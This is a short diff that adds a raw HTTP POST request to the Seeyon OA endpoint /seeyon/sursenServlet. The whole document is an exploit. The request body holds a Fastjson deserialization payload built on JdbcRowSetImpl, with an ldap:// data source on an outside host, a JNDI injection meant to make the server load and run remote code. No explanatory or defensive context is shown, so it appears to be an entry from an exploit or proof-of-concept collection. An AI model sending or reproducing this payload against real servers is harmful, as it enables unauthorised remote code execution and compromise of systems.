@@ -1,0 +1,10 @@
+POST /seeyon/sursenServlet HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 198
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:54.0) Gecko/20100101 Firefox/54.0
+
+sursenData={"name":{"@type":"java.lang.Class","val":"com.sun.rowset.JdbcRowSetImpl"},"f":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://[REDACTED]/nYMfg","autoCommit":"true"}}
